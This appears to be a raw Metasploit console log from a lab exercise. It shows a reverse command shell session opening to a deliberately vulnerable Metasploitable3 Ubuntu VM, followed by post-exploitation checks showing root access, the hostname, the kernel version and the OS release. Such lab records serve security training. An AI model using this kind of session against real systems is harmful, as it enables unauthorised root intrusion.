+[1m[34m[*][0m Command shell session 2 opened (192.168.56.108:4444 -> 192.168.56.121:35074) at 2026-12-22 06:53:38 -0500
+
+[0m# uid=0(root) gid=0(root) groups=0(root),33(www-data)
+# uid=0(root) gid=0(root) groups=0(root),33(www-data)
+root
+x86_64
+# metasploitable3-ub1404
+Linux metasploitable3-ub1404 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux
+NAME="Ubuntu"
+VERSION="14.04, Trusty Tahr"
+ID=ubuntu
+ID_LIKE=debian
+PRETTY_NAME="Ubuntu 14.04 LTS"
+VERSION_ID="14.04"
+HOME_URL="http://www.ubuntu.com/"
+SUPPORT_URL="http://help.ubuntu.com/"
+BUG_REPORT_URL="http://bugs.launchpad.net/ubuntu/"
+# 0
+# 
